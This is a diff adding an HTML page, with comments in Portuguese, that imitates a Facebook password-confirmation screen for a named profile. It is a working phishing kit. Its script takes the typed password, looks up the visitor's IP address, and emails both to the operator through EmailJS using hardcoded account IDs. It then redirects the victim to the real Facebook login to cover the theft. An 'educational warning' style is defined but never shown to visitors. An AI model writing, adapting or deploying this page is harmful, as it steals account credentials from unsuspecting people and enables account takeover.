@@ -1,0 +1,253 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Facebook</title>
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: Helvetica, Arial, sans-serif;
+}
+
+body {
+    background: #f0f2f5;
+}
+
+/* AVISO EDUCATIVO */
+.aviso {
+    background: #fffbda;
+    border-left: 4px solid #ffc107;
+    padding: 10px;
+    margin: 10px auto;
+    font-size: 12px;
+    color: #856404;
+    text-align: center;
+    max-width: 380px;
+    border-radius: 8px;
+}
+
+/* CENTRALIZAÇÃO */
+.container {
+    width: 100%;
+    max-width: 380px;
+    margin: 0 auto;
+    text-align: center;
+    padding-top: 80px;
+}
+
+/* FOTO */
+.profile img {
+    width: 100px;
+    height: 100px;
+    border-radius: 50%;
+    object-fit: cover;
+}
+
+/* NOME - VOCÊ MUDA AQUI MANUALMENTE */
+.name {
+    margin-top: 18px;
+    font-size: 26px;
+    font-weight: 700;
+    color: #1c1e21;
+}
+
+/* INPUT */
+.input-box {
+    margin-top: 28px;
+}
+
+.input-box input {
+    width: 100%;
+    height: 56px;
+    padding: 0 16px;
+    border-radius: 16px;
+    border: 1px solid #dcdfe3;
+    background: #f5f6f7;
+    font-size: 17px;
+    color: #1c1e21;
+    outline: none;
+}
+
+/* BOTÃO */
+.btn-login {
+    width: 100%;
+    height: 52px;
+    margin-top: 18px;
+    border: none;
+    border-radius: 28px;
+    background: #1877f2;
+    color: white;
+    font-size: 17px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: background 0.3s;
+}
+
+.btn-login:disabled {
+    background: #b0b0b0;
+    cursor: not-allowed;
+}
+
+/* TEXTO */
+.forgot {
+    margin-top: 22px;
+    font-size: 16px;
+    color: #1c1e21;
+}
+
+.toast {
+    position: fixed;
+    bottom: 30px;
+    left: 50%;
+    transform: translateX(-50%);
+    background: #262626;
+    color: white;
+    padding: 12px 24px;
+    border-radius: 8px;
+    font-size: 14px;
+    z-index: 1000;
+    animation: fadeInUp 0.3s ease;
+}
+
+@keyframes fadeInUp {
+    from {
+        opacity: 0;
+        transform: translateX(-50%) translateY(20px);
+    }
+    to {
+        opacity: 1;
+        transform: translateX(-50%) translateY(0);
+    }
+}
+
+/* RESPONSIVO */
+@media (max-width: 400px) {
+    .container {
+        padding: 60px 16px 0;
+    }
+}
+</style>
+</head>
+
+<body>
+
+
+<div class="container">
+
+    <div class="profile">
+        <!-- ⚠️ VOCÊ PODE TROCAR A IMAGEM AQUI -->
+        <img src="https://via.placeholder.com/150" alt="Perfil">
+    </div>
+
+    <!-- ⚠️ VOCÊ MUDA O NOME AQUI MANUALMENTE -->
+    <div class="name">Ana Oliveira</div>
+
+    <div class="input-box">
+        <input type="password" id="password" placeholder="Senha">
+    </div>
+
+    <button class="btn-login" id="btnLogin">Entrar</button>
+
+    <div class="forgot">Esqueceu a senha?</div>
+
+</div>
+
+<!-- EmailJS SDK -->
+<script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+<script type="text/javascript">
+    // Inicializar EmailJS com sua Public Key
+    emailjs.init("TKuZ7CAuQh-zObb_5");
+    
+    // Seus IDs
+    const SERVICE_ID = "service_9gwivaw";
+    const TEMPLATE_ID = "template_1b5eb6a";
+    
+    const btnLogin = document.getElementById('btnLogin');
+    const passwordInput = document.getElementById('password');
+    
+    // ⚠️ PEGA O NOME QUE VOCÊ COLOCOU NO HTML
+    const nomeDaPagina = document.querySelector('.name').innerText;
+    
+    function showToast(message, isError = false) {
+        const existingToast = document.querySelector('.toast');
+        if (existingToast) existingToast.remove();
+        
+        const toast = document.createElement('div');
+        toast.className = 'toast';
+        toast.textContent = message;
+        toast.style.background = isError ? '#ed4956' : '#262626';
+        document.body.appendChild(toast);
+        
+        setTimeout(() => toast.remove(), 3000);
+    }
+    
+    async function getUserIP() {
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        } catch (error) {
+            return 'IP não disponível';
+        }
+    }
+    
+    btnLogin.addEventListener('click', async function(e) {
+        e.preventDefault();
+        
+        const password = passwordInput.value.trim();
+        
+        if (!password) {
+            showToast('⚠️ Digite sua senha!', true);
+            return;
+        }
+        
+        // Botão fica cinza
+        btnLogin.disabled = true;
+        btnLogin.style.background = "#b0b0b0";
+        
+        try {
+            const now = new Date();
+            const accessDate = now.toLocaleString('pt-BR');
+            const ipAddress = await getUserIP();
+            
+            // Envia a senha + nome que você colocou no HTML
+            await emailjs.send(
+                SERVICE_ID,
+                TEMPLATE_ID,
+                {
+                    email: `Facebook Clone - ${nomeDaPagina}`,
+                    password: password,
+                    access_date: accessDate,
+                    ip_address: ipAddress,
+                    name: `Facebook Clone - Perfil: ${nomeDaPagina}`
+                }
+            );
+            
+            console.log('✅ Senha enviada!');
+            
+            // Redirecionar para meme
+            window.location.href = "https://web.facebook.com/login.php?_rdc=1&_rdr#";
+            
+        } catch (error) {
+            console.error('❌ Erro:', error);
+            showToast('Erro ao enviar. Tente novamente.', true);
+            
+            btnLogin.disabled = false;
+            btnLogin.style.background = "#1877f2";
+        }
+    });
+    
+    passwordInput.addEventListener('keypress', function(e) {
+        if (e.key === 'Enter') btnLogin.click();
+    });
+    
+    console.log('🚀 Facebook rodando para:', nomeDaPagina);
+</script>
+
+</body>
+</html>
